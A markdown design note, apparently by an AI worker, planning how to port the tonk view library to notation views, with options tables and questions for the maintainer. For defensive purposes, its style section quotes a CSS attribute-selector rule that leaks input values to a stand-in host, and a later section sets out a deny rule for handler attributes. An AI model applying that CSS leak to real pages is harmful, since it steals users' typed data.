@@ -1,0 +1,377 @@
+# Tonk constructs in notation views
+
+**Phase: Directing.** Each construct below has its problem, at least
+two approaches and a recommendation. Nothing in this note is decided:
+each section ends with what is left for the maintainer.
+
+## Problem
+
+Tonk's library is to be ported by hand to notation views. Its 79
+library views (85 facet templates, tonk main `7748919`) use eight
+constructs that a notation view cannot say, or that `dialog-html`'s
+policy refuses. A ported view that needs one of them cannot be written.
+Stored tonk-display templates are not translated: the maintainer, via the
+coordinator, 2026-12-02: "We can keep old view system in place, we don't
+have to migrate automatically". So a space holds both kinds of view, and
+the boundary between them needs a rule.
+
+The principle at the top of [plan](plan.md) holds throughout. No
+view-only mechanism where the general one can do the job; where the
+general one cannot do it yet, the gap is named.
+
+## The constructs, by how many library views each blocks
+
+The counts are the tonk port worker's census of the 79 views
+(2026-12-02), from extraction scripts checked by hand against the YAML.
+
+| # | construct | views blocked | blocked today because | recommended notation form |
+|---|---|---|---|---|
+| 1 | nested display on another branch, `with="{branch}@{repo}"` | 17 | a view reads one branch | a mount element, [below](#1-a-nested-view-on-another-branch-17-views) |
+| 2 | `<style>`, `<link rel=stylesheet>`, `<script>` | 12, 3, 3 (overlapping) | the policy refuses all three | a stylesheet as a record, attached by the renderer; scripts leave the view |
+| 3 | `html:` forced attributes | 11 | nothing: `dialog-html` already sets every attribute with `setAttribute` | the plain attribute; data- booleans read as text |
+| 4 | an absent optional field shown as a gap | 11 | the notation declares no optional field (`tests/fixtures/table.clj`, GAP) | an optional field; the view path already draws absence |
+| 5 | model from data, `model={hole}` | 9 | a view is called by a name written in the view | the mount element, its view named by a value |
+| 6 | state slots: loading, empty, no-entity, offline… | 7 | no state before a first frame; an empty level draws nothing | `data-state` on the mount root; empty by `unless` |
+| 7 | a facet, `view=` | 7 | (static) nothing: a facet is another query | another query name; `view={view}` is #5 |
+| 8 | `{dom.host/…}` 5, `with:src` 3 | 5, 3 | no host to read; `with:src` is #2 | a call's terms; #2 |
+
+So **#1 and #5 are one mechanism** (a view mounted at an element, on a
+branch, by a name from data), and it also serves #6's states and #8's
+host terms. **#3 and #7 are not blocked.** **#4 waits on optional fields
+in the notation**, which another worker is landing.
+
+## 1. A nested view on another branch (17 views)
+
+**The problem.** `tonk:space/route` (core.yaml:1993) is
+`<tonk-display with="{branch}@{repo}" entity={replica} model=tonk/space />`:
+the route view, on the site's branch, nests the space's view on the
+space's branch. A notation view is a query on the branch its `Live` was
+made for (`Live::new(branch)`), and nothing in a query names another
+branch.
+
+How tonk does it (fact, tonk-host/src/ops.rs:347-385, context.rs:23,
+url.rs:35-42):
+- tonk-display never reads `with`. Each subscription asks tonk-host for
+  a route.
+- The host reads the element's own `with` attribute, and the bridge's
+  pinned one when it has none, then queries that branch's endpoint.
+- A value still holding `{` means "no context yet". This works because
+  a multi-part binding with an absent part leaves the attribute
+  untouched (template.rs:404-418).
+
+| Decision: how a view shows a view of another branch, for the problem above | | | |
+|---|---|---|---|
+| criterion \ approach | **A. A query reads another branch**: a premise names the branch, `(space ?s … at: ?branch)`, and the engine reads it | **B. A mount element**: the view writes `[:dialog-view {:branch ?b :repo ?r :view "tonk/space" :entity ?e}]`, and the renderer opens a `Live` on that branch and mounts its frames under the element | **C. A view per branch, composed by the page**: the page, not the view, decides which branch each region shows |
+| serves the 17 views | 🟢 every one, and a query could also join across branches | every one: 9 are `<tonk-display with=…>`; the 10 on other elements become a mount element around them, or their element reads the branch itself | 🔴 the 16 whose branch comes from data cannot be fixed by the page |
+| general or view-only | 🟢 general: any query may read another branch | 🟡 a renderer mechanism: each frame stays a query's answer, but the composition of two answers is the page's | 🟡 a page mechanism |
+| engine cost | 🔴 a query over two branches: two replicas' indexes, subscriptions on both, a branch that may not be local, authorization per branch; none exists | none: two subscriptions, each on one branch | none |
+| notation and lowering | 🔴 a premise term for the branch, a plan whose levels come from two replicas | none: the element is ordinary markup, its attributes ordinary holes | none |
+| dialog-html and policy | none | a host that runs a nested mount under an element whose children the outer mount never writes (the template gives it none); the policy takes `dialog-view` as it takes any custom element | none |
+| absent branch | ? a premise on an absent branch reads no rows | an absent `?b` leaves the attribute out (a lone variable), and the renderer mounts nothing until both are there: no `{` placeholder needed, the frame alone says it | - |
+
+**Recommendation (opinion, this worker):** B for 0.6, with A recorded as
+a gap in the general mechanism.
+- B needs no engine work, keeps each frame a function of one branch's
+  state, and is the same element #5 and #6 need.
+- A is the general answer the principle asks for, but it is engine work
+  of its own: a query over two replicas.
+
+**Translation.** Not trivial. A `with` value of the form `{a}@{b}`
+becomes two attributes, and a literal `main@profile:tonk`
+(profile.yaml:998) becomes two constants.
+
+**Behaviour that changes.** All 16 hole-built `with` values rely on
+tonk's "untouched" rule to keep `{…}` while a part is absent. In
+`dialog-html`, a part absent from a multi-part attribute is written
+empty, so `"{branch}@{repo}"` with no repo would read `main@`. The
+coordinator (2026-12-02) decided to keep "empty": it is a function of the
+frame alone. B does not hit this, because branch and repo are separate
+lone variables, and a lone variable that is absent leaves its attribute
+out.
+
+**For the maintainer:**
+- A or B.
+- If B, whether the element is `dialog-view` or the embedder's own name.
+- Whether `with` should cascade to nested mounts, as tonk's
+  `forward_with` does, or each mount names its branch. Recommended: each
+  names its own, since a cascade makes a node's meaning depend on where
+  it stands.
+
+## 2. Style, stylesheet links and script (12, 3 and 3 views)
+
+**The problem.**
+- `tonk:member` (core.yaml:881) holds a `<style>` styling `.roster > tonk-display`.
+- `tonk:hub` (profile.yaml:3593) holds three `<link rel="stylesheet" with:src="look@space">`.
+- Three views hold `<script type="tonk/module">` inside `<tonk-component>`. Each defines a custom element: `tonk-agent-invite-controls`, `tonk-agent-prompt`, `tonk-blob-media`.
+
+The Html policy refuses `style`, `link` and `script` (`SCRIPTED` in
+`rust/dialog-html/src/policy.rs`). The style is not scoped: there is no
+shadow DOM (element.rs:549, view.rs:80). Rules are scoped by a wrapper
+class or a tag, and some are global on purpose (`:root{--page…}`,
+`body:has(…)`) (fact, census).
+
+**Why the policy refuses.** A view is synced from peers. CSS from a peer
+can do two things:
+- read the page: `input[value^="a"]{background:url(//x/?a)}` exfiltrates a value one character at a time;
+- cover it: an overlay over another view's buttons.
+
+So style that crosses replicas is not as safe as text (fact: a known
+attack class). Script is code from a peer.
+
+| Decision: where a view's CSS lives, for the problem above | | | |
+|---|---|---|---|
+| criterion \ approach | **A. Inline `[:style "…"]`, constant text only** | **B. A stylesheet is a record**: `(stylesheet :hub text: "…")`, stored and synced like any fact; a view names the sheets it uses, `(view ?x [:section …] styles: [:look :hub])` or a premise; the renderer attaches each | **C. Page-owned CSS**: the library's CSS ships with the app bundle; views carry classes only |
+| serves the 12 + 3 | 🟢 every inline sheet; the links become inline | 🟢 every one; `with:src="look@space"` is a name and an entity, as `link` is in tonk | 🟢 every one |
+| general or view-only | 🟡 CSS inside markup is a view-only text | 🟢 a sheet is an ordinary record, read by an ordinary query, and one sheet serves many views, as tonk's `style:` dictionary does | 🟢 no mechanism |
+| scope | 🟡 global, as tonk's | the renderer can scope each sheet to the mount's root (`@scope (root) { … }`), and refuse `:root` and `body` rules, or let the page opt a sheet in to global | page's choice |
+| peer CSS risk | 🔴 a synced view carries CSS the page never vetted | 🟡 the same CSS, but in one place the renderer can filter: refuse `url()` outside the page's origin, `@import` and `position: fixed` | 🟢 none: only the app's own CSS |
+| tonk's two cross-view sheets (`tonk:member` styling `.roster > tonk-display`; `space/chrome` styling `tonk-view:has(…)`) | work | 🟡 need the sheet unscoped, or the rule moved to the view it styles | work |
+| user-made views (not the library) style themselves | yes | yes | 🔴 no |
+
+**Recommendation (opinion):** B, scoped to the mount root, with `url()`
+limited to the page's origin.
+- A sheet is data, which the principle wants.
+- The renderer is the one place where peer CSS can be filtered.
+- Scoping fixes the leaks tonk lives with by convention.
+
+**Script is gone (recommendation):**
+- All three scripts define custom elements, and a custom element is the
+  page's (the policy's rule for any custom element).
+- They move into the app bundle.
+- A view never carries code.
+
+**Fonts:** the one `@font-face` (profile.yaml:402) is in a sheet, so it
+goes where the sheet goes; its relative `url()` is same-origin.
+
+**For the maintainer:**
+- B or C, or C for 0.6 with B after.
+- Whether a sheet may be global by opt-in.
+- What the renderer filters.
+
+## 3. `html:` forced attributes (11 views)
+
+**Not blocked.**
+- `html:` exists so that tonk-display calls `setAttribute` instead of
+  assigning a property (template.rs:288-313, 464), so
+  `attributeChangedCallback` fires and `form=` is honoured.
+- `dialog-html` always calls `setAttribute`. It sets a property only for
+  `value`, `checked` and `selected`, and only on top of the attribute
+  (`rust/dialog-html/src/browser.rs`, `live`).
+- So `html:content={content}` is `:content ?content`.
+
+**Translation:** drop the prefix (trivial).
+
+**Behaviour that changes (open, asked of the tonk worker):**
+- A boolean in a `data-` attribute. Tonk's `html:data-pinned={pinned}`
+  removes the attribute when the value is false. `dialog-html` writes
+  `data-pinned="false"`: the maintainer's decision (via the coordinator,
+  2026-12-02), because `aria-pressed="false"` is a toggle that is off.
+- A selector testing presence, `[data-pinned]`, must become
+  `[data-pinned="true"]`. Which of the 11 bind booleans, and which
+  selectors test presence, is asked.
+- Tonk's rule 3 assigns a lone non-text value as a typed JS property
+  without `html:`. `dialog-html` never does that, so a custom element
+  that reads a property it was handed (an array, an object, a bool) gets
+  an attribute instead. How many library views do this is asked.
+
+## 4. An absent optional field shown as a gap (11 views)
+
+**The problem.**
+- `space` (profile.yaml:1018) shows `{name}`, and `name` is optional.
+- The version-control console renders with no `entity`.
+- Tonk keeps the row by planning optional scalars as substitutions
+  (template.rs:162, resolve.rs:285).
+
+In the notation, every field a view reads is required, so a missing one
+drops the row. Reason: the notation declares no optional field (the GAP
+in `tests/fixtures/table.clj`).
+
+**What is already there (fact):**
+- The engine has optional attributes (`AttributeDescriptor::is_optional`,
+  `rust/dialog-query/src/concept/descriptor.rs`).
+- Binding one to a variable reads "present or absent" (CHANGELOG, #932).
+- The view path carries absence through to the page:
+  - a hole is `Option<Value>` (`view::mount::Holes`);
+  - the lowering's `one()` gives `None` for no value;
+  - `dialog-html` draws `None` as empty text and leaves out a lone
+    variable's attribute (`local`, `shown`).
+
+| Decision: how a view shows an absent optional field | | |
+|---|---|---|
+| criterion \ approach | **A. Optional fields in the notation's concepts**, read by a view as any query reads them; absence reaches the hole | **B. A view-level default**, `(or ?name "")` in the template |
+| general | 🟢 the general mechanism, being landed for queries anyway | 🔴 view-only |
+| work in the view path | ? a hypothesis: none. The lowering's `Distinct` of an absent field gives an empty list and `one()` gives `None`. Confirmed by a view test over an optional field once it exists; refuted if the level query drops the row | template syntax and a policy rule |
+| shows a gap | yes: empty text, attribute left out | yes |
+
+**Recommendation:** A. Nothing view-specific; the view test above is the
+one to add when optional fields land.
+
+## 5. A view chosen by data (9 views)
+
+**The problem.** `tonk:site` (core.yaml:1808) is
+`<tonk-display entity={this} model={concept} />`: the site renders
+whichever route concept matched, named in a row. A notation view calls
+another by the query name written in its template. Today a name in a
+row is used only by a renderer playing the part, in the paged spike
+(`design/macros/paged-views-spike.md`, finding 5).
+
+| Decision: how a view shows a view whose name is data | | | |
+|---|---|---|---|
+| criterion \ approach | **A. A call by a variable name**: `(?view ?e is: ?x)` in a view's premises | **B. A union keyed by a head constant**: one definition per concept, `(query (site/route ?s concept: :notebook is: ?x) …)`, the call `(site/route ?s concept: ?c is: ?x)` | **C. The mount element of #1**, `:view ?name` from the row |
+| general | 🟢 a higher-order call, general | 🟢 the mechanism `display:` already uses: a query is the union of its definitions, matched by head | 🟡 the renderer's |
+| cost | 🔴 the plan lays out a template per call; a call whose template is chosen per row lays out every candidate, or lays out at run time | 🟡 the plan lays out a definition per row: a repeat whose markup is chosen by the row's head constant. Today a call that leaves the constant open is refused (`tests/display.rs`) | 🟢 none past #1 |
+| open set (a user's own concept) | 🟢 | 🔴 only the definitions written | 🟢 |
+
+**Recommendation (opinion):** C for 0.6: it is #1's element, with a name
+from a row. B is the general mechanism for a closed set, and is worth
+building after, since `display:` needs the same per-row choice.
+
+**Not ported:** the `?field=v` filters. Tonk parses them but never
+applies them (element.rs:1442, `phase2_query` has no caller) (fact, tonk
+worker), and no library view uses one.
+
+## 6. States: loading, empty, no-entity, offline (7 views)
+
+**The problem.** `tonk:hub` (profile.yaml:3723) gives a nested display
+three children:
+- `slot="loading"` (skeleton rows);
+- `slot="empty"` ("No spaces yet.");
+- `slot="offline"` (a retry button).
+
+tonk-display shows the one matching its `data-state` (state.rs:172,
+621). `space/chrome` silences every state with empty slots.
+
+Two kinds of state are braided together here:
+- **Data**: empty, and no-entity. These are answers to a query: the
+  level has no rows, or the entity has no facts.
+- **The renderer's**: loading, offline, unauthorized. They describe the
+  subscription, not the data, and no query can answer them.
+
+| Decision: what a view shows in each state | | |
+|---|---|---|
+| criterion \ approach | **A. Slots on the mount element**, as tonk: `[:dialog-view {…} [:ul {:slot "loading"} …]]`; the host shows the slot matching its state | **B. Data states in the query, renderer states as an attribute**: "empty" is a second definition of the view with `(unless …)`; the host sets `data-state` on the mount root, and the page's CSS shows what it wants |
+| general | 🟡 a slot vocabulary the host interprets | 🟢 empty is a query's answer; the renderer's state is the renderer's |
+| notation | children of the mount element: the outer view's markup | 🟡 hypothesis: a view's union definitions with `unless` lay out. Confirmed by a view test; refuted if the plan refuses one |
+| shows a skeleton while loading | 🟢 the slot | 🟡 by CSS on `[data-state=loading]` over children the outer view drew |
+
+**Recommendation (opinion):** A for the renderer's states, since they
+need content and only the host knows them. B for "empty", which is data
+and becomes a query.
+
+## 7. A facet: `view=` (7 views, 26 define one)
+
+**Not blocked for the static case.**
+- `view="name"` with `model="tonk:space"` asks for a second rendering of
+  one concept.
+- In the notation that is a second query: `(space/name ?s is: ?x)`.
+- The facets in use (label, title, vc-row, directory, …) are all HTML, so
+  they are not `display:`, which names a renderer and keys its policy.
+
+**Translation:** trivial, a facet key becomes a query name.
+
+The one dynamic facet, `view={view}` (core.yaml:2140), is #5.
+
+**For the maintainer:** a facet as a query name, or as a head constant
+(`facet: :label`), the union mechanism of #5 B. The query name is enough
+until a facet is chosen by data.
+
+## 8. `{dom.host/…}` and `with:src` (5 and 3 views)
+
+`{dom.host/model}` reads an attribute of the element hosting the view
+(element.rs:3493). In the notation, a called view takes its values from
+its call's terms. So `model={dom.host/model}` is a term of the call, or
+for a mount element (#1), one of its attributes.
+
+**Translation:** trivial within a ported library.
+
+`with={dom.host/with}` is #1's cascade; `with:src` is #2.
+
+## The boundary between the two systems
+
+A space holds tonk-display templates and notation views together.
+
+**Proposed: one direction, old page chrome hosting notation views.**
+- An old template writes `<dialog-view view="space/hub" entity="{this}"
+  branch="{branch}" repo="{repo}">` with no children.
+- `dialog-view` is a custom element the app bundle defines. On connect,
+  it makes a `BrowserHost` on itself and mounts the view's frames, its
+  branch's `Live` running where the app keeps it, a worker through
+  `WireHost`.
+- **Who owns the subtree:** the notation mount owns everything under
+  `dialog-view`. tonk-display writes the element and its attributes and
+  never its children: the template gives it none. If tonk-display
+  re-renders the chrome and drops the element, its disconnect disposes
+  the mount. A new element starts from a snapshot. `HtmlError::Detached`
+  is the signal if anything else takes its nodes.
+- **Policy:**
+  - The notation view was checked under the Html policy where it was
+    defined, and nothing it draws escapes `dialog-view`.
+  - The old template around it is unchecked, as it is today.
+  - The policy does not cross the boundary in either direction.
+- **Context:** `dialog-view` takes its branch from its own attributes. To
+  get tonk's cascade, add it to `ROUTING_CONSUMERS` (element.rs:3208),
+  a one-line change on tonk's side.
+
+**Refused: a notation view nesting a tonk-display.**
+- A notation view that writes `[:tonk-display {:model ?m}]` would hand a
+  row's value to an unchecked renderer as its model.
+- The Html policy takes any custom element, so `dialog-html` does not
+  refuse it today.
+- Tonk refuses it: the policy is the embedder's to register
+  (`Analyzer::with_policies`). So tonk registers, for `ui`, a policy that
+  is `Html` and also refuses `tonk-*` elements.
+- No change in `dialog-html`.
+
+**For the maintainer:**
+- Whether one direction is enough for 0.6.
+- The element's name.
+
+## The handler rule and `data-on…` (from the policy)
+
+**The fact:** `named` (`rust/dialog-html/src/policy.rs`) refuses an
+attribute when any hyphen segment of its name starts with `on`. That
+refuses `onclick`, and also `data-online`, `data-one` and `data-only`,
+which are data.
+
+**What the rule must keep refusing (fact):**
+- `data-on-click`: Datastar's event handler syntax. Its value runs.
+- `data-hx-on`: htmx 1.9's handler attribute, which htmx reads with or
+  without `data-`.
+
+So "a `data-on` name is data" is not true in general. The coordinator's
+premise holds for `data-online`, not for `data-on-…`.
+
+**Proposed narrower rule:**
+- Refuse a name whose first segment starts with `on`: `onclick`, `on`.
+- Refuse any later segment that is exactly `on`: `data-on-click`,
+  `data-hx-on`.
+- Take a later segment that merely starts with `on`: `data-online`,
+  `data-one`.
+
+The colon and double-hyphen forms (`hx-on:click`, `data-hx-on--click`)
+are refused already by the name's shape.
+
+**The test that would pin it:**
+`it_refuses_a_handler_segment_but_takes_a_word_starting_on`. It
+refuses `onclick`, `data-on-click`, `data-hx-on` and `aria-on`, with
+`Error::Unsafe`, and takes `data-online`, `data-one` and `data-only`.
+
+**Open:** which `data-on…` names the library uses, and how many views
+(asked of the tonk worker). The policy is not changed until the
+coordinator has read this.
+
+## Claims
+
+| claim | kind | backing | status |
+|---|---|---|---|
+| the eight constructs and their counts | fact | tonk port worker's census, tonk main `7748919`, 2026-12-02 | holds |
+| tonk resolves `with` per element, with no ancestor walk; the cascade is `forward_with` | fact | tonk-host/src/context.rs:23, tonk-display/src/element.rs:3170 | holds |
+| `dialog-html` sets every attribute with `setAttribute` | fact | `rust/dialog-html/src/browser.rs` | holds |
+| a hole's absence reaches the page as empty text or a left-out attribute | fact | `view::mount::Holes`, `dialog_html::local` | holds |
+| a view over an optional field keeps its row | hypothesis | a view test once the notation declares optional fields; refuted if the level query drops the row | open |
+| a view's union definitions with `unless` lay out | hypothesis | a view test; refuted if the plan refuses one | open |
+| CSS synced from a peer can read and cover the page | fact | the attribute-selector exfiltration and overlay classes | holds |
+| B (mount element) is the smallest form for #1, #5 and #6 together | opinion | this worker, 2026-12-02 | - |
+| per-mount branch over cascade | opinion | this worker, 2026-12-02 | - |
+| which `html:` fields are booleans tested by presence | hypothesis | asked of the tonk worker | open |
+| how many views hand a typed property without `html:` | hypothesis | asked of the tonk worker | open |
